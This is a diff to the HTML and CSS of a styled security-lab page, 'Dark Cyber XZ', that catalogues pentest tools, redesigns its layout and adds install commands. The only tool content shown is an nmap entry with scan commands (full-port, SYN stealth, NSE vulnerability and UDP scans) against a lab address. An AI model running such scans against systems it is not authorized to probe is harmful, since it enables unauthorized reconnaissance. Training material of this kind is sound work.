@@ -4,29 +4,34 @@
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>DARK CYBER XZ // BLACKSITE RESEARCH DIVISION</title>
-  <!-- Google Fonts: Orbitron & Share Tech Mono -->
+  
+  <!-- Premium Fonts: Orbitron (Headings), Rajdhani (UI Text), JetBrains Mono (Crisp Code) -->
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;600;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Orbitron:wght@500;700;800;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
 
   <style>
     :root {
       --bg-base: #010408;
       --bg-panel: #030a14;
-      --bg-card: #030f1e;
-      --bg-card-hover: #071a33;
+      --bg-card: #041224;
+      --bg-card-hover: #071c38;
       --cyan: #00e5ff;
-      --cyan-dim: rgba(0, 229, 255, 0.15);
-      --cyan-glow: 0 0 15px rgba(0, 229, 255, 0.45);
+      --cyan-bright: #38f0ff;
+      --cyan-dim: rgba(0, 229, 255, 0.12);
+      --cyan-glow: 0 0 20px rgba(0, 229, 255, 0.35);
       --green: #00ff88;
       --green-dim: rgba(0, 255, 136, 0.12);
-      --red: #ff0055;
-      --border: #082d40;
-      --border-bright: #00e5ff88;
-      --text-main: #e0f4ff;
-      --text-dim: #5c849e;
-      --font-display: 'Orbitron', -apple-system, sans-serif;
-      --font-code: 'Share Tech Mono', monospace;
+      --amber: #ffaa00;
+      --red: #ff2a5f;
+      --border: #0a253b;
+      --border-focus: #00e5ff88;
+      --text-main: #f0f8ff;
+      --text-muted: #6b8ea8;
+      --text-dim: #41617a;
+      --font-display: 'Orbitron', sans-serif;
+      --font-ui: 'Rajdhani', sans-serif;
+      --font-code: 'JetBrains Mono', monospace;
     }
 
     * {
@@ -39,23 +44,23 @@
     body {
       background-color: var(--bg-base);
       color: var(--text-main);
-      font-family: var(--font-code);
+      font-family: var(--font-ui);
       min-height: 100vh;
       overflow-x: hidden;
       background-image: 
-        radial-gradient(ellipse at 50% 0%, rgba(0, 229, 255, 0.08) 0%, transparent 65%),
-        linear-gradient(rgba(0, 229, 255, 0.03) 1px, transparent 1px),
-        linear-gradient(90deg, rgba(0, 229, 255, 0.03) 1px, transparent 1px);
-      background-size: 100% 100%, 32px 32px, 32px 32px;
-      line-height: 1.5;
+        radial-gradient(circle at 50% 0%, rgba(0, 229, 255, 0.07) 0%, transparent 60%),
+        linear-gradient(rgba(0, 229, 255, 0.02) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(0, 229, 255, 0.02) 1px, transparent 1px);
+      background-size: 100% 100%, 40px 40px, 40px 40px;
+      line-height: 1.6;
     }
 
     /* Top Tactical Navigation */
     .header-bar {
       border-bottom: 1px solid var(--border);
-      background: rgba(3, 10, 20, 0.85);
-      backdrop-filter: blur(10px);
-      padding: 14px 24px;
+      background: rgba(1, 6, 14, 0.88);
+      backdrop-filter: blur(12px);
+      padding: 16px 32px;
       display: flex;
       justify-content: space-between;
       align-items: center;
@@ -66,13 +71,13 @@
 
     .brand-title {
       font-family: var(--font-display);
-      font-size: 16px;
+      font-size: 17px;
       font-weight: 900;
-      letter-spacing: 2.5px;
+      letter-spacing: 3px;
       color: #ffffff;
       display: flex;
       align-items: center;
-      gap: 12px;
+      gap: 14px;
     }
 
     .brand-title .cyan-glitch {
@@ -83,30 +88,30 @@
     .status-badge {
       display: inline-flex;
       align-items: center;
-      gap: 8px;
-      padding: 5px 12px;
-      font-size: 11px;
-      letter-spacing: 1.5px;
+      gap: 10px;
+      padding: 6px 16px;
+      font-size: 12px;
+      letter-spacing: 2px;
       background: var(--cyan-dim);
       border: 1px solid var(--cyan);
       color: var(--cyan);
       text-transform: uppercase;
       font-family: var(--font-display);
-      box-shadow: 0 0 10px rgba(0,229,255,0.2);
+      box-shadow: 0 0 12px rgba(0, 229, 255, 0.2);
     }
 
     .pulse-dot {
-      width: 7px;
-      height: 7px;
+      width: 8px;
+      height: 8px;
       background: var(--cyan);
       border-radius: 50%;
-      box-shadow: 0 0 8px var(--cyan);
-      animation: pulse 1.8s infinite;
+      box-shadow: 0 0 10px var(--cyan);
+      animation: pulse 2s infinite;
     }
 
     @keyframes pulse {
       0%, 100% { opacity: 1; transform: scale(1); }
-      50% { opacity: 0.3; transform: scale(0.8); }
+      50% { opacity: 0.3; transform: scale(0.75); }
     }
 
     /* Mobile Viewport Switcher */
@@ -114,22 +119,22 @@
       display: none;
       background: var(--bg-panel);
       border-bottom: 1px solid var(--border);
-      padding: 8px 16px;
-      gap: 10px;
+      padding: 10px 16px;
+      gap: 12px;
     }
 
     .switch-tab {
       flex: 1;
-      padding: 10px;
+      padding: 12px;
       background: transparent;
       border: 1px solid var(--border);
-      color: var(--text-dim);
+      color: var(--text-muted);
       font-family: var(--font-display);
       font-size: 12px;
-      letter-spacing: 1px;
+      letter-spacing: 1.5px;
       cursor: pointer;
       text-align: center;
-      transition: all 0.2s ease;
+      transition: all 0.25s ease;
     }
 
     .switch-tab.active {
@@ -139,11 +144,11 @@
       box-shadow: var(--cyan-glow);
     }
 
-    /* Main War Room HUD Layout */
+    /* Main Grid Layout with Relaxed Breathing Room */
     .war-room-container {
       display: grid;
-      grid-template-columns: 380px 1fr;
-      height: calc(100vh - 61px);
+      grid-template-columns: 420px 1fr;
+      height: calc(100vh - 67px);
       overflow: hidden;
     }
 
@@ -157,53 +162,52 @@
     }
 
     .catalog-search {
-      padding: 16px;
+      padding: 20px;
       border-bottom: 1px solid var(--border);
-      background: rgba(1, 4, 8, 0.4);
+      background: rgba(1, 4, 8, 0.6);
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
     }
 
     .search-input {
       width: 100%;
-      background: #010408;
+      background: #020812;
       border: 1px solid var(--border);
       color: var(--cyan);
-      padding: 10px 14px;
+      padding: 12px 16px;
       font-family: var(--font-code);
       font-size: 13px;
       outline: none;
-      transition: border-color 0.2s;
+      transition: all 0.2s ease;
     }
 
     .search-input:focus {
       border-color: var(--cyan);
-      box-shadow: 0 0 10px rgba(0, 229, 255, 0.2);
+      box-shadow: 0 0 12px rgba(0, 229, 255, 0.25);
     }
 
     .category-filters {
       display: flex;
-      gap: 6px;
-      margin-top: 10px;
+      gap: 8px;
       overflow-x: auto;
       padding-bottom: 4px;
     }
 
-    .category-filters::-webkit-scrollbar {
-      height: 3px;
-    }
-    .category-filters::-webkit-scrollbar-thumb {
-      background: var(--border);
-    }
+    .category-filters::-webkit-scrollbar { height: 3px; }
+    .category-filters::-webkit-scrollbar-thumb { background: var(--border); }
 
     .filter-btn {
       background: transparent;
       border: 1px solid var(--border);
-      color: var(--text-dim);
-      font-family: var(--font-code);
-      font-size: 10px;
-      padding: 4px 8px;
+      color: var(--text-muted);
+      font-family: var(--font-display);
+      font-size: 11px;
+      letter-spacing: 1px;
+      padding: 6px 12px;
       cursor: pointer;
       white-space: nowrap;
-      text-transform: uppercase;
+      transition: all 0.2s;
     }
 
     .filter-btn.active, .filter-btn:hover {
@@ -215,39 +219,36 @@
     .lab-items-list {
       flex: 1;
       overflow-y: auto;
-      padding: 12px;
+      padding: 16px 20px;
       display: flex;
       flex-direction: column;
-      gap: 10px;
+      gap: 14px;
     }
 
-    .lab-items-list::-webkit-scrollbar {
-      width: 4px;
-    }
-    .lab-items-list::-webkit-scrollbar-thumb {
-      background: var(--border);
-    }
+    .lab-items-list::-webkit-scrollbar { width: 5px; }
+    .lab-items-list::-webkit-scrollbar-thumb { background: var(--border); }
 
-    /* Lab Card */
+    /* Lab Card with Generous Padding & Depth */
     .lab-card {
       background: var(--bg-card);
       border: 1px solid var(--border);
-      padding: 14px;
+      padding: 18px 20px;
       cursor: pointer;
-      transition: all 0.2s ease;
+      transition: all 0.25s cubic-bezier(0.16, 1, 0.3, 1);
       position: relative;
     }
 
     .lab-card:hover {
       background: var(--bg-card-hover);
       border-color: var(--cyan);
-      transform: translateX(4px);
+      transform: translateX(6px);
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.4);
     }
 
     .lab-card.active {
-      background: #05162a;
+      background: #061930;
       border-color: var(--cyan);
-      box-shadow: 0 0 15px rgba(0, 229, 255, 0.25);
+      box-shadow: 0 0 20px rgba(0, 229, 255, 0.25);
     }
 
     .lab-card.active::before {
@@ -256,7 +257,7 @@
       left: 0;
       top: 0;
       bottom: 0;
-      width: 3px;
+      width: 4px;
       background: var(--cyan);
       box-shadow: var(--cyan-glow);
     }
@@ -265,45 +266,49 @@
       display: flex;
       justify-content: space-between;
       align-items: center;
-      margin-bottom: 6px;
+      margin-bottom: 8px;
     }
 
     .card-badge {
-      font-size: 9px;
-      letter-spacing: 1.5px;
+      font-size: 11px;
+      letter-spacing: 2px;
       color: var(--cyan);
       font-family: var(--font-display);
+      font-weight: 700;
     }
 
     .card-category {
-      font-size: 9px;
+      font-size: 11px;
+      letter-spacing: 1px;
       text-transform: uppercase;
-      padding: 2px 6px;
-      background: rgba(0,0,0,0.4);
+      padding: 3px 8px;
+      background: rgba(0, 0, 0, 0.5);
       border: 1px solid var(--border);
-      color: var(--text-dim);
+      color: var(--text-muted);
+      font-family: var(--font-display);
     }
 
     .card-title {
       font-family: var(--font-display);
-      font-size: 13px;
-      font-weight: 700;
-      color: #fff;
-      letter-spacing: 1px;
-      margin-bottom: 4px;
+      font-size: 15px;
+      font-weight: 800;
+      color: #ffffff;
+      letter-spacing: 1.5px;
+      margin-bottom: 6px;
     }
 
     .card-desc {
-      font-size: 11px;
-      color: var(--text-dim);
-      line-height: 1.4;
+      font-family: var(--font-ui);
+      font-size: 13.5px;
+      color: var(--text-muted);
+      line-height: 1.5;
       display: -webkit-box;
       -webkit-line-clamp: 2;
       -webkit-box-orient: vertical;
       overflow: hidden;
     }
 
-    /* Right Panel: War Room Execution & Cheatsheet */
+    /* Right Panel: Execution Chamber & Detailed Sections */
     .lab-execution-chamber {
       display: flex;
       flex-direction: column;
@@ -314,21 +319,21 @@
 
     /* Chamber Top Control Bar */
     .chamber-header {
-      padding: 20px 28px;
+      padding: 24px 36px;
       border-bottom: 1px solid var(--border);
-      background: rgba(3, 15, 30, 0.4);
+      background: rgba(3, 14, 28, 0.5);
       display: flex;
       justify-content: space-between;
-      align-items: flex-start;
-      gap: 20px;
+      align-items: center;
+      gap: 24px;
     }
 
     .selected-lab-title {
       font-family: var(--font-display);
-      font-size: 22px;
+      font-size: 24px;
       font-weight: 900;
-      color: #fff;
-      letter-spacing: 2px;
+      color: #ffffff;
+      letter-spacing: 2.5px;
       display: flex;
       align-items: center;
       gap: 12px;
@@ -340,28 +345,29 @@
     }
 
     .selected-lab-meta {
+      font-family: var(--font-display);
       font-size: 12px;
-      color: var(--text-dim);
+      color: var(--text-muted);
       margin-top: 6px;
-      letter-spacing: 0.5px;
+      letter-spacing: 1.5px;
     }
 
     .chamber-actions {
       display: flex;
-      gap: 10px;
+      gap: 14px;
     }
 
     .btn-cyan-solid {
       background: var(--cyan);
       color: #010408;
       font-family: var(--font-display);
-      font-size: 12px;
-      font-weight: 800;
-      padding: 10px 20px;
+      font-size: 13px;
+      font-weight: 900;
+      padding: 12px 24px;
       border: none;
       cursor: pointer;
-      letter-spacing: 1.5px;
-      box-shadow: 0 0 15px rgba(0, 229, 255, 0.4);
+      letter-spacing: 2px;
+      box-shadow: 0 0 18px rgba(0, 229, 255, 0.4);
       transition: all 0.2s ease;
       display: flex;
       align-items: center;
@@ -370,20 +376,21 @@
     }
 
     .btn-cyan-solid:hover {
-      background: #33ecff;
-      box-shadow: 0 0 25px rgba(0, 229, 255, 0.7);
-      transform: translateY(-1px);
+      background: var(--cyan-bright);
+      box-shadow: 0 0 28px rgba(0, 229, 255, 0.7);
+      transform: translateY(-2px);
     }
 
     .btn-wireframe {
       background: transparent;
       color: var(--cyan);
       font-family: var(--font-display);
-      font-size: 12px;
-      padding: 10px 16px;
+      font-size: 13px;
+      font-weight: 700;
+      padding: 12px 20px;
       border: 1px solid var(--cyan);
       cursor: pointer;
-      letter-spacing: 1px;
+      letter-spacing: 1.5px;
       transition: all 0.2s ease;
       white-space: nowrap;
     }
@@ -393,21 +400,100 @@
       box-shadow: var(--cyan-glow);
     }
 
-    /* Content Area: Split Terminal & Commands Reference */
+    /* Content Area: Spaced Out Sections */
     .chamber-content-scroll {
       flex: 1;
       overflow-y: auto;
-      padding: 24px 28px;
+      padding: 32px 36px;
       display: flex;
       flex-direction: column;
-      gap: 24px;
+      gap: 36px;
     }
 
-    .chamber-content-scroll::-webkit-scrollbar {
-      width: 6px;
+    .chamber-content-scroll::-webkit-scrollbar { width: 6px; }
+    .chamber-content-scroll::-webkit-scrollbar-thumb { background: var(--border); }
+
+    /* Section Titles */
+    .hud-section-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 16px;
+      padding-bottom: 8px;
+      border-bottom: 1px solid var(--border);
     }
-    .chamber-content-scroll::-webkit-scrollbar-thumb {
-      background: var(--border);
+
+    .hud-section-title {
+      font-family: var(--font-display);
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 2.5px;
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .hud-section-title::before {
+      content: '//';
+      color: var(--cyan);
+      font-weight: 900;
+    }
+
+    .hud-section-tag {
+      font-family: var(--font-code);
+      font-size: 11px;
+      color: var(--cyan);
+      background: var(--cyan-dim);
+      padding: 3px 10px;
+      border: 1px solid var(--border);
+    }
+
+    /* Dedicated Linux Installation Module */
+    .install-box {
+      background: #020b17;
+      border: 1px solid #0e3754;
+      padding: 20px 24px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      position: relative;
+    }
+
+    .install-box::before {
+      content: 'LINUX ARCHITECTURE';
+      position: absolute;
+      top: -10px;
+      right: 20px;
+      background: #0e3754;
+      color: var(--cyan);
+      font-family: var(--font-display);
+      font-size: 10px;
+      letter-spacing: 1.5px;
+      padding: 2px 8px;
+    }
+
+    .install-desc {
+      font-family: var(--font-ui);
+      font-size: 15px;
+      color: var(--text-muted);
+    }
+
+    .code-pill-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: #010408;
+      border: 1px solid var(--border);
+      padding: 12px 18px;
+      gap: 16px;
+    }
+
+    .code-pill-text {
+      font-family: var(--font-code);
+      font-size: 13.5px;
+      color: var(--green);
+      word-break: break-all;
     }
 
     /* Terminal Console */
@@ -416,61 +502,58 @@
       border: 1px solid var(--border);
       display: flex;
       flex-direction: column;
-      box-shadow: inset 0 0 30px rgba(0,0,0,0.8);
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.6);
     }
 
     .terminal-topbar {
-      background: #020a16;
+      background: #030e1c;
       border-bottom: 1px solid var(--border);
-      padding: 8px 14px;
+      padding: 10px 18px;
       display: flex;
       justify-content: space-between;
       align-items: center;
-      font-size: 11px;
-      letter-spacing: 1px;
-      color: var(--text-dim);
+      font-size: 12px;
+      font-family: var(--font-display);
+      letter-spacing: 1.5px;
+      color: var(--text-muted);
     }
 
     .terminal-dots {
       display: flex;
-      gap: 6px;
+      gap: 7px;
     }
     .tdot {
-      width: 8px;
-      height: 8px;
+      width: 9px;
+      height: 9px;
       border-radius: 50%;
       background: var(--border);
     }
     .tdot.active {
       background: var(--cyan);
-      box-shadow: 0 0 6px var(--cyan);
+      box-shadow: 0 0 8px var(--cyan);
     }
 
     .terminal-body {
-      padding: 16px;
-      min-height: 220px;
-      max-height: 320px;
+      padding: 20px;
+      min-height: 240px;
+      max-height: 340px;
       overflow-y: auto;
       font-family: var(--font-code);
-      font-size: 12px;
-      line-height: 1.6;
+      font-size: 13px;
+      line-height: 1.7;
       color: var(--cyan);
     }
 
-    .terminal-body::-webkit-scrollbar {
-      width: 4px;
-    }
-    .terminal-body::-webkit-scrollbar-thumb {
-      background: var(--border);
-    }
+    .terminal-body::-webkit-scrollbar { width: 4px; }
+    .terminal-body::-webkit-scrollbar-thumb { background: var(--border); }
 
     .term-line {
-      margin-bottom: 4px;
+      margin-bottom: 6px;
       word-break: break-all;
     }
-    .term-cmd { color: #ffffff; font-weight: bold; }
+    .term-cmd { color: #ffffff; font-weight: 700; }
     .term-success { color: var(--green); }
-    .term-warn { color: #ffd700; }
+    .term-warn { color: var(--amber); }
     .term-err { color: var(--red); }
     .term-dim { color: var(--text-dim); }
 
@@ -479,14 +562,15 @@
       align-items: center;
       background: #010408;
       border-top: 1px solid var(--border);
-      padding: 8px 14px;
+      padding: 10px 18px;
     }
 
     .term-prompt {
       color: var(--cyan);
-      font-weight: bold;
-      margin-right: 10px;
-      font-size: 13px;
+      font-weight: 700;
+      font-family: var(--font-code);
+      margin-right: 12px;
+      font-size: 14px;
     }
 
     .term-input {
@@ -495,169 +579,140 @@
       border: none;
       outline: none;
       font-family: var(--font-code);
-      color: #fff;
-      font-size: 13px;
-    }
-
-    /* Command Reference Cheatsheet Section */
-    .reference-section-title {
-      font-family: var(--font-display);
-      font-size: 14px;
-      letter-spacing: 2px;
       color: #ffffff;
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      margin-bottom: 14px;
-      padding-bottom: 6px;
-      border-bottom: 1px solid var(--border);
+      font-size: 13.5px;
     }
 
-    .reference-section-title::before {
-      content: '//';
-      color: var(--cyan);
-      font-weight: bold;
-    }
-
+    /* Clean Command Grid Cheatsheet */
     .command-grid {
       display: grid;
       grid-template-columns: 1fr;
-      gap: 12px;
+      gap: 16px;
     }
 
     .command-box {
       background: var(--bg-card);
       border: 1px solid var(--border);
-      padding: 14px 18px;
+      padding: 18px 24px;
       display: flex;
       flex-direction: column;
-      gap: 8px;
+      gap: 12px;
       transition: all 0.2s ease;
     }
 
     .command-box:hover {
-      border-color: var(--border-bright);
-      background: #041427;
+      border-color: var(--border-focus);
+      background: #051830;
+      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.3);
     }
 
     .cmd-header {
       display: flex;
       justify-content: space-between;
       align-items: center;
+      gap: 16px;
     }
 
     .cmd-label {
       font-family: var(--font-display);
-      font-size: 12px;
-      letter-spacing: 1px;
+      font-size: 13.5px;
+      letter-spacing: 1.5px;
       color: #ffffff;
-      font-weight: 700;
+      font-weight: 800;
     }
 
     .cmd-actions {
       display: flex;
-      gap: 6px;
+      gap: 8px;
     }
 
     .btn-action-sm {
       background: rgba(0, 229, 255, 0.08);
       border: 1px solid var(--border);
       color: var(--cyan);
-      font-family: var(--font-code);
+      font-family: var(--font-display);
       font-size: 11px;
-      padding: 3px 8px;
+      font-weight: 700;
+      letter-spacing: 1px;
+      padding: 6px 14px;
       cursor: pointer;
       transition: all 0.2s;
+      white-space: nowrap;
     }
 
     .btn-action-sm:hover {
       background: var(--cyan);
       color: #010408;
-      box-shadow: 0 0 8px var(--cyan);
+      box-shadow: 0 0 10px var(--cyan);
     }
 
     .cmd-syntax-wrapper {
       background: #010408;
-      border: 1px solid #061e2c;
-      padding: 8px 12px;
+      border: 1px solid #08283d;
+      padding: 12px 18px;
       font-family: var(--font-code);
-      font-size: 12.5px;
+      font-size: 13.5px;
       color: var(--cyan);
       overflow-x: auto;
       white-space: pre-wrap;
+      line-height: 1.5;
     }
 
     .cmd-explanation {
-      font-size: 11.5px;
-      color: var(--text-dim);
-      line-height: 1.4;
+      font-family: var(--font-ui);
+      font-size: 14.5px;
+      color: var(--text-muted);
+      line-height: 1.5;
     }
 
     /* Bottom Telemetry Bar */
     .telemetry-footer {
       border-top: 1px solid var(--border);
-      background: rgba(3, 10, 20, 0.95);
-      padding: 10px 24px;
+      background: rgba(1, 6, 14, 0.95);
+      padding: 12px 32px;
       display: flex;
       flex-wrap: wrap;
       justify-content: space-between;
       align-items: center;
-      font-size: 11px;
+      font-size: 12px;
       font-family: var(--font-display);
-      letter-spacing: 1px;
-      color: var(--text-dim);
+      letter-spacing: 1.5px;
+      color: var(--text-muted);
     }
 
     .telemetry-items {
       display: flex;
-      gap: 20px;
+      gap: 24px;
       flex-wrap: wrap;
     }
 
     .telemetry-val {
       color: var(--cyan);
-      font-weight: 700;
+      font-weight: 800;
     }
 
     /* Responsive Adjustments */
     @media (max-width: 992px) {
-      .view-switcher {
-        display: flex;
-      }
-
+      .view-switcher { display: flex; }
       .war-room-container {
         grid-template-columns: 1fr;
         height: auto;
-        min-height: calc(100vh - 105px);
+        min-height: calc(100vh - 110px);
       }
+      .lab-catalog { display: flex; }
+      .lab-execution-chamber { display: none; }
 
-      .lab-catalog {
-        display: flex;
-      }
-
-      .lab-execution-chamber {
-        display: none;
-      }
-
-      /* State when mobile toggles to view chamber */
-      .show-chamber .lab-catalog {
-        display: none;
-      }
-      .show-chamber .lab-execution-chamber {
-        display: flex;
-      }
+      .show-chamber .lab-catalog { display: none; }
+      .show-chamber .lab-execution-chamber { display: flex; }
 
       .chamber-header {
         flex-direction: column;
+        align-items: flex-start;
+        padding: 20px;
       }
-
-      .chamber-actions {
-        width: 100%;
-      }
-
-      .chamber-actions button {
-        flex: 1;
-      }
+      .chamber-actions { width: 100%; }
+      .chamber-actions button { flex: 1; }
+      .chamber-content-scroll { padding: 20px; }
     }
   </style>
 </head>
@@ -678,7 +733,7 @@
 
   <!-- Mobile View Toggle Switcher -->
   <div class="view-switcher" id="mobileSwitcher">
-    <button class="switch-tab active" id="tabCatalog" onclick="switchView('catalog')">LAB DIRECTORY</button>
+    <button class="switch-tab active" id="tabCatalog" onclick="switchView('catalog')">LAB ARSENAL</button>
     <button class="switch-tab" id="tabChamber" onclick="switchView('chamber')">WAR ROOM TERMINAL</button>
   </div>
 
@@ -688,7 +743,7 @@
     <!-- Left Sidebar: Lab Catalog -->
     <aside class="lab-catalog">
       <div class="catalog-search">
-        <input type="text" id="toolSearch" class="search-input" placeholder="SEARCH RECON / EXPLOIT / CRACKING MODULES..." oninput="filterTools()">
+        <input type="text" id="toolSearch" class="search-input" placeholder="Search reconnaissance, exploits, cracking..." oninput="filterTools()">
         <div class="category-filters">
           <button class="filter-btn active" onclick="setCategory('ALL', this)">ALL (16)</button>
           <button class="filter-btn" onclick="setCategory('RECON', this)">RECON</button>
@@ -699,21 +754,21 @@
       </div>
 
       <div class="lab-items-list" id="labList">
-        <!-- Rendered via JS -->
+        <!-- Injected via JS -->
       </div>
     </aside>
 
-    <!-- Right Panel: Execution Chamber & Cheatsheet -->
+    <!-- Right Panel: Execution Chamber & Detailed Cheatsheet -->
     <section class="lab-execution-chamber">
 
       <!-- Chamber Header -->
       <div class="chamber-header">
         <div>
           <h1 class="selected-lab-title" id="activeToolName">
-            <span class="accent">//</span> NMAP RECON ENGINE
+            <span class="accent">//</span> NMAP NETWORK ENGINE
           </h1>
           <p class="selected-lab-meta" id="activeToolMeta">
-            CATEGORY: NETWORK RECONNAISSANCE // ID: LAB-02 // ADVERSARY CLEARANCE ACTIVE
+            CATEGORY: RECON // LAB // 01 // STATUS: ACTIVE IN MEMORY
           </p>
         </div>
         <div class="chamber-actions">
@@ -727,45 +782,71 @@
       <!-- Scrollable Chamber Content -->
       <div class="chamber-content-scroll">
 
-        <!-- Live CLI Sandbox -->
-        <div class="terminal-container">
-          <div class="terminal-topbar">
-            <div class="terminal-dots">
-              <div class="tdot active"></div>
-              <div class="tdot"></div>
-              <div class="tdot"></div>
+        <!-- SECTION 1: LINUX INSTALLATION & SETUP -->
+        <div>
+          <div class="hud-section-header">
+            <div class="hud-section-title">LINUX INSTALLATION &amp; DEPLOYMENT</div>
+            <div class="hud-section-tag">KALI / DEBIAN / ARCH</div>
+          </div>
+          <div class="install-box">
+            <div class="install-desc" id="installDesc">
+              Install the package and all required runtime dependencies using the native Linux package manager or official repository.
             </div>
-            <span id="activeTerminalTag">WAR-ROOM CLI // LIVE SANDBOX</span>
-            <span>STATUS: READY</span>
-          </div>
-          <div class="terminal-body" id="terminalOutput">
-            <!-- Simulated Logs Here -->
-          </div>
-          <div class="terminal-input-bar">
-            <span class="term-prompt">dx08@blacksite:~#</span>
-            <input type="text" id="cliCommandInput" class="term-input" placeholder="Type custom command or click 'RUN' below..." onkeydown="handleInputKey(event)">
+            <div class="code-pill-row">
+              <span class="code-pill-text" id="installCommandText">sudo apt update && sudo apt install nmap -y</span>
+              <button class="btn-action-sm" onclick="copyInstallCmd()">COPY INSTALL</button>
+            </div>
           </div>
         </div>
 
-        <!-- Detailed Tool Commands & Syntax Cheatsheet -->
+        <!-- SECTION 2: LIVE CLI SIMULATOR TERMINAL -->
         <div>
-          <div class="reference-section-title">COMMAND SYNTAX &amp; OPERATIONAL REFERENCE</div>
+          <div class="hud-section-header">
+            <div class="hud-section-title">INTERACTIVE SANDBOX CLI</div>
+            <div class="hud-section-tag">EXECUTION ENGINE</div>
+          </div>
+          <div class="terminal-container">
+            <div class="terminal-topbar">
+              <div class="terminal-dots">
+                <div class="tdot active"></div>
+                <div class="tdot"></div>
+                <div class="tdot"></div>
+              </div>
+              <span id="activeTerminalTag">NMAP ENGINE // SIMULATOR</span>
+              <span>BUFFER: ONLINE</span>
+            </div>
+            <div class="terminal-body" id="terminalOutput">
+              <!-- Logs rendered here -->
+            </div>
+            <div class="terminal-input-bar">
+              <span class="term-prompt">dx08@blacksite:~#</span>
+              <input type="text" id="cliCommandInput" class="term-input" placeholder="Type custom flags or choose from cheatsheet..." onkeydown="handleInputKey(event)">
+            </div>
+          </div>
+        </div>
+
+        <!-- SECTION 3: PRACTICAL COMMAND CHEATSHEET -->
+        <div>
+          <div class="hud-section-header">
+            <div class="hud-section-title">PRACTICAL SYNTAX &amp; WEAPONIZED CHEATSHEET</div>
+            <div class="hud-section-tag">READY TO COPY</div>
+          </div>
           <div class="command-grid" id="commandGrid">
-            <!-- Dynamic Command Boxes injected via JS -->
+            <!-- Commands injected dynamically via JS -->
           </div>
         </div>
 
       </div>
 
-      <!-- Telemetry Footer Bar -->
+      <!-- Bottom Telemetry Bar -->
       <footer class="telemetry-footer">
         <div class="telemetry-items">
           <div>CORE: <span class="telemetry-val">ONLINE</span></div>
-          <div>ACTIVE LABS: <span class="telemetry-val">16/16</span></div>
-          <div>SANDBOX: <span class="telemetry-val">UNRESTRICTED</span></div>
-          <div>ENCRYPTION: <span class="telemetry-val">AES-256-GCM</span></div>
+          <div>ACTIVE ARSENAL: <span class="telemetry-val">16 MODULES</span></div>
+          <div>SANDBOX: <span class="telemetry-val">ISOLATED</span></div>
+          <div>CYPHER: <span class="telemetry-val">AES-256-GCM</span></div>
         </div>
-        <div>LATENCY: <span class="telemetry-val">18ms</span> // NODE: DX08-ALPHA</div>
+        <div>LATENCY: <span class="telemetry-val">16ms</span> // NODE: DX08-ALPHA</div>
       </footer>
 
     </section>
@@ -773,7 +854,7 @@
   </main>
 
   <script>
-    // Audio Synth Feedback for True Cyber Feel
+    // Audio Feedback for Tactical Experience
     let audioCtx = null;
     function playBeep(freq = 880, duration = 0.05) {
       try {
@@ -789,55 +870,54 @@
         gain.connect(audioCtx.destination);
         osc.start();
         osc.stop(audioCtx.currentTime + duration);
-      } catch (e) {
-        // audio muted or unsupported
-      }
+      } catch (e) {}
     }
 
-    // Comprehensive Database of Tools & Detailed Practical Commands
+    // Comprehensive Database of 16 Tools with Dedicated Linux Installation & Practical Commands
     const TOOLS_DB = [
       {
         id: 'nmap',
         name: 'NMAP NETWORK ENGINE',
         category: 'RECON',
         badge: 'LAB // 01',
-        desc: 'Industry standard network mapping, OS fingerprinting, stealth TCP SYN scanning, and NSE script vulnerability assessment.',
+        desc: 'Port scanner, OS fingerprinting engine, and network discovery framework with extensive NSE scripting.',
+        installCmd: 'sudo apt update && sudo apt install nmap -y',
+        installNotes: 'Pre-installed on Kali Linux. For Arch Linux: sudo pacman -S nmap',
         defaultCmd: 'nmap -sV -sC -O -T4 10.10.10.50',
         commands: [
           {
-            title: 'Aggressive Service & OS Scan',
-            syntax: 'nmap -sV -sC -O -T4 -p- 10.10.10.50',
-            desc: 'Scans all 65,535 TCP ports, runs default NSE scripts, performs banner grabbing, and detects OS versions.'
+            title: 'Full TCP Port Scan with Service Detection',
+            syntax: 'nmap -p- -sV -sC -T4 -Pn 10.10.10.50',
+            desc: 'Probes all 65,535 ports without ping discovery (-Pn), runs safe default vulnerability scripts, and fingerprints service banners.'
           },
           {
-            title: 'Fast Stealth Port Probe',
-            syntax: 'nmap -sS -Pn --top-ports 1000 --min-rate 2000 10.10.10.50',
-            desc: 'Sends raw SYN packets without completing the 3-way handshake to evade simple stateful firewall detection.'
+            title: 'Fast Stealth SYN Probe',
+            syntax: 'nmap -sS --top-ports 1000 --min-rate 2500 -T4 10.10.10.50',
+            desc: 'Sends half-open raw TCP SYN packets to map open ports quickly without establishing a full TCP 3-way handshake.'
           },
           {
-            title: 'Vulnerability Script Engine Scan',
-            syntax: 'nmap --script=vuln -sV 10.10.10.50',
-            desc: 'Loads standard NSE vulnerability modules to check for known CVEs, unpatched SSL bugs, and misconfigurations.'
+            title: 'Vulnerability Script Engine (NSE)',
+            syntax: 'nmap --script=vuln -sV -p 80,443,445 10.10.10.50',
+            desc: 'Applies specific vulnerability discovery scripts against target HTTP and SMB services to detect unpatched CVEs.'
           },
           {
-            title: 'UDP Protocol & Service Enumeration',
+            title: 'Comprehensive UDP Service Enumeration',
             syntax: 'nmap -sU --top-ports 100 -sV 10.10.10.50',
-            desc: 'Discovers exposed UDP infrastructure including DNS (53), SNMP (161), and NTP (123).'
+            desc: 'Identifies critical exposed UDP endpoints such as DNS (53), SNMP (161), and TFTP (69).'
           }
         ],
         simOutput: [
           'Starting Nmap 7.94 ( https://nmap.org ) at 2025-05-10 03:14 UTC',
